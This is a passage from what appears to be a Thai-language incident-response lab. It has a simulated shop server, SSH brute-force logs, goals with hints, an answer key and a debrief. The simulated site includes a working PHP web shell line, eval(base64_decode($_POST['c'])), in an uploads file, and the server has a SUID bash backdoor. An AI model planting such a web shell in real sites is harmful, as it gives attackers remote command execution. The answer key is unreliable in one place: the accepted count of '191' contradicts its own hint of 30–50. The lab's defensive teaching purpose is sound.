pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T23:30:00.966683+07:00 shop-server CRON[9173]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T23:40:04.942124+07:00 shop-server CRON[4543]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T23:50:10.454098+07:00 shop-server CRON[8414]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n"},{"path":"/home/somchai","type":"d","owner":"somchai","mode":"750"},{"path":"/home/somchai/notes.txt","owner":"somchai","mode":"644","content":"ตรวจ: auth.log, SUID, web root\n"},{"path":"/home/nong","type":"d","owner":"nong","mode":"750"},{"path":"/var/www/html/index.php","owner":"www-data","mode":"644","content":"<?php echo 'Welcome to the shop'; ?>\n"},{"path":"/var/www/html/config.php","owner":"www-data","mode":"640","content":"<?php $db_pass = getenv('DB_PASS'); ?>\n"},{"path":"/var/www/html/uploads","type":"d","owner":"www-data","mode":"777"},{"path":"/var/www/html/uploads/photo1.jpg","owner":"www-data","mode":"644","content":"(JPEG data)\n"},{"path":"/var/www/html/uploads/photo2.jpg","owner":"www-data","mode":"644","content":"(JPEG data)\n"},{"path":"/var/www/html/uploads/.img.php","owner":"www-data","mode":"666","content":"<?php if(isset($_POST['c'])){ eval(base64_decode($_POST['c'])); } ?>\n"},{"path":"/tmp","type":"d","owner":"root","mode":"1777"},{"path":"/tmp/.hidden","type":"d","owner":"root","mode":"755"},{"path":"/tmp/.hidden/bash","owner":"root","mode":"4755","content":"(ไฟล์ไบนารีจำลองของ bash — lab ไม่มีโปรแกรมจริง)\n"},{"path":"/usr/bin/passwd","owner":"root","mode":"4755","content":"(binary)\n"},{"path":"/usr/bin/sudo","owner":"root","mode":"4755","content":"(binary)\n"},{"path":"/usr/bin/su","owner":"root","mode":"4755","content":"(binary)\n"},{"path":"/usr/bin/mount","owner":"root","mode":"4755","content":"(binary)\n"},{"path":"/usr/bin/chsh","owner":"root","mode":"4755","content":"(binary)\n"},{"path":"/usr/bin/ls","owner":"root","mode":"755","content":"(binary)\n"},{"path":"/root","type":"d","owner":"root","mode":"700"},{"path":"/usr/bin/gpasswd","owner":"root","group":"root","mode":"4755","content":"ELF\n"},{"path":"/usr/bin/newgrp","owner":"root","group":"root","mode":"4755","content":"ELF\n"},{"path":"/usr/bin/chfn","owner":"root","group":"root","mode":"4755","content":"ELF\n"},{"path":"/usr/bin/pkexec","owner":"root","group":"root","mode":"4755","content":"ELF\n"},{"path":"/usr/bin/umount","owner":"root","group":"root","mode":"4755","content":"ELF\n"},{"path":"/usr/bin/fusermount3","owner":"root","group":"root","mode":"4755","content":"ELF\n"},{"path":"/usr/bin/expiry","owner":"root","group":"root","mode":"4755","content":"ELF\n"},{"path":"/usr/bin/chage","owner":"root","group":"root","mode":"4755","content":"ELF\n"},{"path":"/usr/bin/cat","owner":"root","group":"root","mode":"755","content":"ELF\n"},{"path":"/usr/bin/cp","owner":"root","group":"root","mode":"755","content":"ELF\n"},{"path":"/usr/bin/grep","owner":"root","group":"root","mode":"755","content":"ELF\n"},{"path":"/usr/bin/find","owner":"root","group":"root","mode":"755","content":"ELF\n"},{"path":"/usr/bin/awk","owner":"root","group":"root","mode":"755","content":"ELF\n"},{"path":"/usr/bin/sed","owner":"root","group":"root","mode":"755","content":"ELF\n"},{"path":"/usr/bin/tar","owner":"root","group":"root","mode":"755","content":"ELF\n"},{"path":"/usr/bin/gzip","owner":"root","group":"root","mode":"755","content":"ELF\n"},{"path":"/usr/bin/sort","owner":"root","group":"root","mode":"755","content":"ELF\n"},{"path":"/usr/bin/uniq","owner":"root","group":"root","mode":"755","content":"ELF\n"},{"path":"/var/www/html/lib","type":"d","owner":"www-data","group":"www-data","mode":"755"},{"path":"/var/www/html/assets","type":"d","owner":"www-data","group":"www-data","mode":"755"},{"path":"/var/www/html/vendor","type":"d","owner":"www-data","group":"www-data","mode":"755"},{"path":"/var/www/html/vendor/view-0.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // user helper 899\nfunction f3862() { return 86; }\n"},{"path":"/var/www/html/lib/mail-1.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // search helper 676\nfunction f8356() { return 4; }\n"},{"path":"/var/www/html/vendor/order-2.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // search helper 91\nfunction f7427() { return 85; }\n"},{"path":"/var/www/html/lib/view-3.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // cart helper 454\nfunction f9350() { return 12; }\n"},{"path":"/var/www/html/vendor/view-4.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // mail helper 827\nfunction f3837() { return 55; }\n"},{"path":"/var/www/html/lib/order-5.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 236\nfunction f9248() { return 92; }\n"},{"path":"/var/www/html/vendor/order-6.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // cart helper 647\nfunction f6465() { return 98; }\n"},{"path":"/var/www/html/lib/cart-7.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // mail helper 544\nfunction f3682() { return 24; }\n"},{"path":"/var/www/html/assets/cart-8.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // user helper 145\nfunction f4887() { return 83; }\n"},{"path":"/var/www/html/vendor/view-9.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // cart helper 423\nfunction f2653() { return 55; }\n"},{"path":"/var/www/html/vendor/view-10.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 419\nfunction f5981() { return 74; }\n"},{"path":"/var/www/html/vendor/util-11.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // mail helper 834\nfunction f7075() { return 34; }\n"},{"path":"/var/www/html/assets/mail-12.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 785\nfunction f1547() { return 93; }\n"},{"path":"/var/www/html/assets/mail-13.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // cart helper 132\nfunction f3062() { return 22; }\n"},{"path":"/var/www/html/vendor/view-14.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 468\nfunction f8779() { return 59; }\n"},{"path":"/var/www/html/assets/order-15.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // cart helper 121\nfunction f1565() { return 81; }\n"},{"path":"/var/www/html/lib/util-16.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // mail helper 224\nfunction f7678() { return 32; }\n"},{"path":"/var/www/html/assets/util-17.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 673\nfunction f376() { return 81; }\n"},{"path":"/var/www/html/vendor/order-18.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 17\nfunction f3149() { return 21; }\n"},{"path":"/var/www/html/vendor/cart-19.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 446\nfunction f3084() { return 40; }\n"},{"path":"/var/www/html/vendor/util-20.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 302\nfunction f5753() { return 8; }\n"},{"path":"/var/www/html/vendor/mail-21.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // user helper 927\nfunction f6577() { return 62; }\n"},{"path":"/var/www/html/assets/view-22.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 558\nfunction f3403() { return 13; }\n"},{"path":"/var/www/html/vendor/view-23.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 239\nfunction f3999() { return 82; }\n"},{"path":"/var/www/html/assets/cart-24.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // mail helper 867\nfunction f1508() { return 25; }\n"},{"path":"/var/www/html/vendor/order-25.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // mail helper 45\nfunction f5283() { return 67; }\n"},{"path":"/var/www/html/assets/util-26.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // cart helper 904\nfunction f3012() { return 13; }\n"},{"path":"/var/www/html/lib/util-27.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // user helper 52\nfunction f6324() { return 66; }\n"},{"path":"/var/www/html/vendor/order-28.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // user helper 940\nfunction f4433() { return 36; }\n"},{"path":"/var/www/html/lib/cart-29.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // mail helper 522\nfunction f1511() { return 11; }\n"},{"path":"/var/www/html/lib/util-30.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // mail helper 881\nfunction f7755() { return 97; }\n"},{"path":"/var/www/html/vendor/view-31.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 792\nfunction f8193() { return 50; }\n"},{"path":"/var/www/html/assets/cart-32.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // user helper 189\nfunction f1875() { return 33; }\n"},{"path":"/var/www/html/vendor/view-33.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // user helper 740\nfunction f7677() { return 36; }\n"},{"path":"/var/www/html/vendor/util-34.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 242\nfunction f7839() { return 97; }\n"},{"path":"/var/www/html/assets/cart-35.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 1\nfunction f5546() { return 76; }\n"},{"path":"/var/www/html/lib/util-36.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 480\nfunction f81() { return 72; }\n"},{"path":"/var/www/html/vendor/mail-37.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 62\nfunction f7663() { return 56; }\n"},{"path":"/var/www/html/lib/util-38.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // cart helper 350\nfunction f5664() { return 71; }\n"},{"path":"/var/www/html/assets/mail-39.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // mail helper 599\nfunction f739() { return 42; }\n"},{"path":"/var/www/html/assets/order-40.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 740\nfunction f5055() { return 50; }\n"},{"path":"/var/www/html/vendor/mail-41.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 780\nfunction f1269() { return 15; }\n"},{"path":"/var/www/html/assets/view-42.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // user helper 96\nfunction f4620() { return 89; }\n"},{"path":"/var/www/html/vendor/mail-43.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // search helper 649\nfunction f2462() { return 99; }\n"},{"path":"/var/www/html/lib/view-44.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // mail helper 266\nfunction f4358() { return 10; }\n"},{"path":"/var/www/html/vendor/view-45.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // mail helper 891\nfunction f4407() { return 39; }\n"},{"path":"/var/www/html/lib/order-46.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // cart helper 742\nfunction f8513() { return 15; }\n"},{"path":"/var/www/html/lib/order-47.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 880\nfunction f1773() { return 20; }\n"},{"path":"/var/www/html/assets/util-48.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // search helper 785\nfunction f2165() { return 24; }\n"},{"path":"/var/www/html/lib/view-49.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // cart helper 999\nfunction f9598() { return 43; }\n"},{"path":"/var/www/html/vendor/util-50.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // user helper 16\nfunction f7109() { return 92; }\n"},{"path":"/var/www/html/vendor/cart-51.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // cart helper 430\nfunction f6627() { return 44; }\n"},{"path":"/var/www/html/assets/util-52.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // cart helper 826\nfunction f8811() { return 71; }\n"},{"path":"/var/www/html/lib/mail-53.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // user helper 851\nfunction f3211() { return 48; }\n"},{"path":"/var/www/html/vendor/util-54.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // cart helper 472\nfunction f1796() { return 6; }\n"},{"path":"/var/www/html/lib/cart-55.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // cart helper 198\nfunction f179() { return 69; }\n"},{"path":"/var/www/html/vendor/mail-56.css","owner":"www-data","group":"www-data","mode":"644","content":"<?php // cart helper 404\nfunction f5219() { return 23; }\n"},{"path":"/var/www/html/vendor/cart-57.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php // user helper 204\nfunction f4692() { return 14; }\n"},{"path":"/var/www/html/assets/view-58.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // cart helper 774\nfunction f4352() { return 56; }\n"},{"path":"/var/www/html/assets/order-59.js","owner":"www-data","group":"www-data","mode":"644","content":"<?php // order helper 840\nfunction f7982() { return 38; }\n"},{"path":"/var/www/html/lib/retrieval.php","owner":"www-data","group":"www-data","mode":"644","content":"<?php\n// document retrieval helper (no dynamic code execution here)\nfunction retrieval($id) { return $id; }\n"},{"path":"/var/www/html/assets/app.js","owner":"www-data","group":"www-data","mode":"644","content":"// evaluate cart total\nfunction evaluateCart(c) { return c.length; }\n"}],"goals":[{"id":"g0","text":"login เข้าเซิร์ฟเวอร์ (รหัสผ่าน Admin#2026)","check":{"type":"loggedIn"},"hints":["พิมพ์ชื่อบัญชีของคุณที่ login:","จากนั้นรหัสผ่าน Admin#2026","ชื่อ = ชื่อที่คุณ login เว็บแอป"]},{"id":"g1","text":"หาไฟล์ที่มี SUID ทั้งระบบ (find ... -perm -4000)","check":{"type":"ran","re":"^(sudo\\s+)?find\\s+/.*-perm\\s+[-/]?4000"},"hints":["find / แล้วตามด้วยเงื่อนไข","-perm -4000 คือบิต setuid ถูกเปิด และอย่าลืม -type f","find / -perm -4000 -type f 2>/dev/null"]},{"id":"q1","text":"คำถาม: ในรายการ SUID มี 1 ไฟล์ที่ผิดที่ผิดทาง path เต็มคืออะไร","check":{"type":"answer","accept":["/tmp/.hidden/bash"]},"hints":["ไฟล์ SUID ปกติอยู่ใน /usr/bin","โปรแกรมระบบไม่ควรอยู่ใน /tmp และโฟลเดอร์ซ่อน","อยู่ใต้ /tmp ในโฟลเดอร์ที่ขึ้นต้นด้วยจุด"]},{"id":"g2","text":"นับ login ที่ล้มเหลวใน /var/log/auth.log ด้วย grep","check":{"type":"ran","re":"grep.*Failed"},"hints":["grep ค้นข้อความ ใช้ -c นับบรรทัดที่ตรง","ค้นคำว่า Failed password","grep -c 'Failed password' /var/log/auth.log"]},{"id":"q2","text":"คำถาม: มี 'Failed password' ทั้งหมดกี่บรรทัด","check":{"type":"answer","accept":["191"]},"hints":["ใช้ผลจาก grep -c","ถ้าไฟล์อ่านไม่ได้ ตรวจว่าคุณอยู่กลุ่ม adm (id)","ตัวเลขสองหลัก ระหว่าง 30–50"]},{"id":"g3","text":"สรุปจำนวนครั้งต่อ IP ด้วย pipeline: grep | cut | sort | uniq -c","check":{"type":"ran","re":"uniq\\s+-c"},"hints":["IP อยู่ฟิลด์ที่ 9 เมื่อแบ่งด้วยช่องว่าง","grep ... | cut -d' ' -f9 | sort | uniq -c","ปิดท้ายด้วย | sort -rn เพื่อเรียงมากไปน้อย"]},{"id":"q3","text":"คำถาม: IP ไหนพยายาม login ผิดมากที่สุด (ยังไม่ต้องสรุปว่าเป็นผู้บุก ดูข้อต่อไป)","check":{"type":"answer","accept":["198.51.100.77"]},"hints":["grep Failed ไฟล์ | awk '{print $(NF-3)}' | sort | uniq -c | sort -rn | head","หรือ cut/awk ตามที่เรียน","เมื่อเห็นแล้วลอง grep Accepted ด้วย IP นั้น"]},{"id":"q4","text":"คำถาม: มี IP ภายนอกที่ล้มเหลวแล้ว \"login สำเร็จ (Accepted)\" หรือไม่ — IP นั้นสำเร็จในชื่อบัญชีใด (ตอบชื่อบัญชี) — ไม่ใช่ IP ที่ล้มเหลวมากสุดเสมอไป","check":{"type":"answer","accept":["nong"]},"hints":["grep Accepted /var/log/auth.log | grep -v 192.168","ดูบรรทัดที่เป็น IP ภายนอก","ตรวจ IP ของ q3 ด้วยว่ามี Accepted ไหม"]},{"id":"q6","text":"คำถามเพิ่ม: IP ใดที่ล้มเหลวแล้วสำเร็จจากภายนอก (ผู้บุกจริง) ตอบเป็น IP","check":{"type":"answer","accept":["203.0.113.45"]},"hints":["grep Accepted /var/log/auth.log | grep -v 192.168","IP ภายนอกที่ปรากฏในบรรทัด Accepted","ตามต่อด้วย grep 203.0.113.45 /var/log/auth.log | head"]},{"id":"q7","text":"คำถามเพิ่ม: 198.51.100.77 ล้มเหลว 140 ครั้ง แต่เคยสำเร็จ (Accepted) หรือไม่ (ตอบ เคย หรือ ไม่เคย)","check":{"type":"answer","accept":["ไม่เคย"]},"hints":["grep 198.51.100.77 /var/log/auth.log | grep Accepted","ถ้าไม่มีผลลัพธ์ = ไม่เคย","สแกนเนอร์ที่ไม่เคยเข้าได้ ให้บล็อก/เฝ้าดูแต่ไม่ใช่เหตุร้ายแรงที่สุด"]},{"id":"g4","text":"ค้นหา web shell: grep -r หา eval ใน /var/www/html","check":{"type":"ran","re":"grep\\s+(-\\w+\\s+)*-?\\w*r\\w*\\s+.*eval"},"hints":["grep -r ค้นแบบเจาะลงโฟลเดอร์ย่อย ค้นคำว่า eval","บางไฟล์คุณอ่านไม่ได้จึงมี Permission denied ปิดเสียงรบกวนด้วย 2>/dev/null","grep -r eval /var/www/html 2>/dev/null"]},{"id":"q5","text":"คำถาม: path เต็มของ web shell คืออะไร (grep -r eval อาจเจอไฟล์ที่ไม่ใช่ เช่น retrieval.php — ต้องเปิดดูเนื้อหา)","check":{"type":"answer","accept":["/var/www/html/uploads/.img.php"]},"hints":["ดูผลจาก grep -r","อยู่ในโฟลเดอร์ที่เว็บให้ผู้ใช้อัปโหลด","/var/www/html/uploads/.img..."]},{"id":"g5","text":"ลบ web shell ออก","check":{"type":"missing","path":"/var/www/html/uploads/.img.php"},"hints":["rm ลบไฟล์ (ใช้ path เต็ม)","ลองลบดูเลย: โฟลเดอร์ uploads เป็น 777 ใครก็ลบไฟล์ข้างในได้ ทั้งที่ไม่ใช่เจ้าของ นี่คือปัญหาของสิทธิ์ที่หลวม","rm /var/www/html/uploads/.img.php"]},{"id":"g6","text":"ปิด backdoor SUID bash (ลบไฟล์ หรืออย่างน้อยถอดบิต SUID)","check":{"type":"mode","path":"/tmp/.hidden/bash","noBits":"4000","orMissing":true},"hints":["ควรลบทิ้ง แต่ถอดบิตก็นับ","sudo rm หรือ sudo chmod u-s","sudo rm /tmp/.hidden/bash"]},{"id":"g7","text":"แก้โฟลเดอร์ uploads ไม่ให้ใครก็เขียนได้ (ตั้งเป็น 755)","check":{"type":"mode","path":"/var/www/html/uploads","noBits":"002"},"hints":["สิทธิ์ปัจจุบันคือ 777","คุณไม่ใช่เจ้าของโฟลเดอร์ (www-data) จึงต้องใช้ sudo","sudo chmod 755 /var/www/html/uploads"]}],"debrief":"สรุปเหตุการณ์: ผู้โจมตีจาก 203.0.113.45 ไล่เดารหัสผ่าน SSH ราว 30 ครั้งและเข้าได้ที่บัญชี nong (รหัสผ่านอ่อน) แล้วใช้ sudo คัดลอก bash ไปไว้ที่ /tmp/.hidden พร้อมเปิดบิต SUID เพื่อกลับมาเป็น root ได้ทุกเมื่อ และมี web shell ใน uploads (777) ที่รันคำสั่งผ่านเว็บ สิ่งที่ต้องรายงานในงานจริง: ไทม์ไลน์ (03:02 เริ่ม brute force, 03:41 เข้าได้, 03:44 สร้าง backdoor), บัญชีที่ถูกยึด (nong ต้องรีเซ็ตรหัสผ่านและตรวจ sudoers), ช่องทางที่ปิดแล้ว, สิ่งที่ยังต้องทำ (บล็อก IP, เปิด key-only SSH และ fail2ban, ตรวจหา persistence อื่น, สืบว่า nong ใช้รหัสผ่านซ้ำที่อื่นหรือไม่)"}
+{
+  "id": "A1-L02",
+  "module": "A1",
+  "level": "กลาง",
+  "minutes": 30,
+  "learner": "somchai",
+  "title": "ล่าร่องรอยหลังเว็บเซิร์ฟเวอร์ถูกบุก",
+  "story": "ตี 3 ระบบ monitoring แจ้งว่ามีการ login ผิดจำนวนมากที่ shop-server คุณเป็นแอดมินที่ถูกปลุกมาตรวจ งานคือไล่หาว่าใครเข้ามา เข้ามาได้อย่างไร ทิ้งอะไรไว้ แล้วปิดช่องทางเหล่านั้น ใช้ทักษะจากบท A1: find, grep, pipe, sort, uniq, สิทธิ์พิเศษ SUID และ sudo (บัญชีของคุณอยู่ในกลุ่ม sudo และ adm) ชื่อผู้ใช้คือชื่อบัญชีเว็บแอปของคุณ รหัสผ่านเซิร์ฟเวอร์คือ Admin#2026 ที่อยู่ IP ในโจทย์เป็นช่วงที่สงวนไว้สำหรับตัวอย่าง ไม่ใช่เครื่องจริง หมายเหตุ: log และเว็บไซต์ในโจทย์นี้มีข้อมูลปกติปนอยู่เยอะ รวมถึงสแกนเนอร์ที่เข้าไม่ได้และไฟล์ที่ดูน่าสงสัยแต่ไม่ใช่ จึงต้องตรวจให้แน่ใจก่อนสรุป",
+  "host": "shop-server",
+  "login": true,
+  "umask": "022",
+  "groups": {
+    "somchai": 1000,
+    "nong": 1001,
+    "sudo": 27,
+    "adm": 4,
+    "www-data": 33
+  },
+  "users": {
+    "somchai": {
+      "uid": 1000,
+      "primary": "somchai",
+      "groups": [
+        "sudo",
+        "adm"
+      ],
+      "home": "/home/somchai"
+    },
+    "nong": {
+      "uid": 1001,
+      "primary": "nong",
+      "groups": [],
+      "home": "/home/nong"
+    },
+    "www-data": {
+      "uid": 33,
+      "primary": "www-data",
+      "groups": [],
+      "home": "/var/www"
+    }
+  },
+  "passwords": {
+    "somchai": "Admin#2026",
+    "root": "not-given",
+    "nong": "nong-secret",
+    "www-data": "x"
+  },
+  "start": {
+    "user": "somchai",
+    "cwd": "/home/somchai"
+  },
+  "files": [
+    {
+      "path": "/etc/passwd",
+      "owner": "root",
+      "mode": "644",
+      "content": "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nbin:x:2:2:bin:/bin:/usr/sbin/nologin\nsys:x:3:3:sys:/dev:/usr/sbin/nologin\nsync:x:4:65534:sync:/bin:/bin/sync\ngames:x:5:60:games:/usr/games:/usr/sbin/nologin\nman:x:6:12:man:/var/cache/man:/usr/sbin/nologin\nlp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin\nmail:x:8:8:mail:/var/mail:/usr/sbin/nologin\nnews:x:9:9:news:/var/spool/news:/usr/sbin/nologin\nuucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin\nproxy:x:13:13:proxy:/bin:/usr/sbin/nologin\nlist:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin\nirc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin\n_apt:x:42:65534::/nonexistent:/usr/sbin/nologin\nnobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin\nsystemd-network:x:998:998:systemd Network Management:/:/usr/sbin/nologin\nsystemd-resolve:x:997:997:systemd Resolver:/:/usr/sbin/nologin\nmessagebus:x:100:104::/nonexistent:/usr/sbin/nologin\nsshd:x:101:65534::/run/sshd:/usr/sbin/nologin\npostfix:x:102:105::/var/spool/postfix:/usr/sbin/nologin\nmysql:x:103:106:MySQL Server:/nonexistent:/bin/false\nntp:x:104:107::/nonexistent:/usr/sbin/nologin\nredis:x:105:108::/var/lib/redis:/usr/sbin/nologin\nsomchai:x:1000:1000:Somchai:/home/somchai:/bin/bash\nnong:x:1001:1001:Nong (sales):/home/nong:/bin/bash\n"
+    },
+    {
+      "path": "/var/log/auth.log",
+      "owner": "root",
+      "group": "adm",
+      "mode": "640",
+      "content": "2026-12-05T00:10:16.904586+07:00 shop-server CRON[3385]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T00:20:20.208531+07:00 shop-server CRON[4721]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T00:30:18.637937+07:00 shop-server CRON[7227]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T00:40:13.326718+07:00 shop-server CRON[5599]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T00:50:17.597490+07:00 shop-server CRON[9542]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n2026-12-05T01:00:00.197919+07:00 shop-server CRON[6463]: pam_unix(cron:session): session closed for user root(uid=0) by (uid=0)\n2026-12-05T01:00:00.857666+07:00 shop-server sshd[9624]: Failed password for test from 198.51.100.77 port 48017 ssh2\n2026-12-05T01:00:11.550174+07:00 shop-server sshd[9330]: Failed password for test from 198.51.100.77 port 45488 ssh2\n2026-12-05T01:00:22.620551+07:00 shop-server sshd[6719]: Failed password for admin from 198.51.100.77 port 43420 ssh2\n2026-12-05T01:00:33.916823+07:00 shop-server sshd[9994]: Failed password for user from 198.51.100.77 port 39498 ssh2\n2026-12-05T01:00:44.314174+07:00 shop-server sshd[2262]: Failed password for ubuntu from 198.51.100.77 port 30888 ssh2\n2026-12-05T01:00:55.738826+07:00 shop-server sshd[5734]: Failed password for postgres from 198.51.100.77 port 48743 ssh2\n2026-12-05T01:01:06.674742+07:00 shop-server sshd[1533]: Failed password for ubuntu from 198.51.100.77 port 45113 ssh2\n2026-12-05T01:01:17.662663+07:00 shop-server sshd[7157]: Failed password for test from 198.51.100.77 port 50645 ssh2\n2026-12-05T01:01:28.778068+07:00 shop-server sshd[2468]: Failed password for git from 198.51.100.77 port 54950 ssh2\n2026-12-05T01:01:39.313899+07:00 shop-server sshd[2564]: Failed password for git from 198.51.100.77 port 48096 ssh2\n2026-12-05T01:01:50.574510+07:00 shop-server sshd[6495]: Failed password for oracle from 198.51.100.77 port 56406 ssh2\n2026-12-05T01:02:01.919229+07:00 shop-server sshd[1139]: Failed password for postgres from 198.51.100.77 port 58776 ssh2\n2026-12-05T01:02:12.734562+07:00 shop-server sshd[5318]: Failed password for admin from 198.51.100.77 port 46645 ssh2\n2026-12-05T01:02:23.967565+07:00 shop-server sshd[5778]: Failed password for root from 198.51.100.77 port 38689 ssh2\n2026-12-05T01:02:32.796709+07:00 shop-server sshd[2438]: Invalid user pi from 203.0.113.202 port 50221\n2026-12-05T01:02:34.252875+07:00 shop-server sshd[2350]: Failed password for postgres from 198.51.100.77 port 48857 ssh2\n2026-12-05T01:02:45.437411+07:00 shop-server sshd[5925]: Failed password for ubuntu from 198.51.100.77 port 41079 ssh2\n2026-12-05T01:02:56.134810+07:00 shop-server sshd[4409]: Failed password for user from 198.51.100.77 port 41383 ssh2\n2026-12-05T01:03:07.820294+07:00 shop-server sshd[3963]: Failed password for git from 198.51.100.77 port 40673 ssh2\n2026-12-05T01:03:18.581820+07:00 shop-server sshd[3093]: Failed password for oracle from 198.51.100.77 port 44710 ssh2\n2026-12-05T01:03:29.557809+07:00 shop-server sshd[6617]: Failed password for git from 198.51.100.77 port 30345 ssh2\n2026-12-05T01:03:40.325674+07:00 shop-server sshd[1277]: Failed password for oracle from 198.51.100.77 port 45433 ssh2\n2026-12-05T01:03:51.882151+07:00 shop-server sshd[6147]: Failed password for git from 198.51.100.77 port 55381 ssh2\n2026-12-05T01:04:02.200356+07:00 shop-server sshd[5563]: Failed password for user from 198.51.100.77 port 59333 ssh2\n2026-12-05T01:04:13.528396+07:00 shop-server sshd[5716]: Failed password for postgres from 198.51.100.77 port 37132 ssh2\n2026-12-05T01:04:24.996666+07:00 shop-server sshd[6984]: Failed password for admin from 198.51.100.77 port 42149 ssh2\n2026-12-05T01:04:35.584766+07:00 shop-server sshd[3964]: Failed password for ubuntu from 198.51.100.77 port 54615 ssh2\n2026-12-05T01:04:46.785914+07:00 shop-server sshd[2446]: Failed password for postgres from 198.51.100.77 port 37019 ssh2\n2026-12-05T01:04:57.469194+07:00 shop-server sshd[5688]: Failed password for user from 198.51.100.77 port 37187 ssh2\n2026-12-05T01:05:08.701093+07:00 shop-server sshd[5540]: Failed password for test from 198.51.100.77 port 35093 ssh2\n2026-12-05T01:05:19.245981+07:00 shop-server sshd[5469]: Failed password for admin from 198.51.100.77 port 55939 ssh2\n2026-12-05T01:05:30.825587+07:00 shop-server sshd[4721]: Failed password for ubuntu from 198.51.100.77 port 48534 ssh2\n2026-12-05T01:05:41.116698+07:00 shop-server sshd[3897]: Failed password for oracle from 198.51.100.77 port 51058 ssh2\n2026-12-05T01:05:52.838834+07:00 shop-server sshd[9590]: Failed password for git from 198.51.100.77 port 52600 ssh2\n2026-12-05T01:06:03.847685+07:00 shop-server sshd[2139]: Failed password for test from 198.51.100.77 port 58869 ssh2\n2026-12-05T01:06:14.944405+07:00 shop-server sshd[5964]: Failed password for test from 198.51.100.77 port 44020 ssh2\n2026-12-05T01:06:25.609270+07:00 shop-server sshd[3656]: Failed password for oracle from 198.51.100.77 port 30915 ssh2\n2026-12-05T01:06:36.543478+07:00 shop-server sshd[9441]: Failed password for oracle from 198.51.100.77 port 52285 ssh2\n2026-12-05T01:06:47.985183+07:00 shop-server sshd[3020]: Failed password for ubuntu from 198.51.100.77 port 38289 ssh2\n2026-12-05T01:06:58.690981+07:00 shop-server sshd[8434]: Failed password for root from 198.51.100.77 port 44342 ssh2\n2026-12-05T01:07:09.685705+07:00 shop-server sshd[7221]: Failed password for oracle from 198.51.100.77 port 33404 ssh2\n2026-12-05T01:07:20.878074+07:00 shop-server sshd[3545]: Failed password for test from 198.51.100.77 port 31878 ssh2\n2026-12-05T01:07:31.827950+07:00 shop-server sshd[2369]: Failed password for postgres from 198.51.100.77 port 44289 ssh2\n2026-12-05T01:07:42.685260+07:00 shop-server sshd[3993]: Failed password for user from 198.51.100.77 port 43111 ssh2\n2026-12-05T01:07:53.477651+07:00 shop-server sshd[4956]: Failed 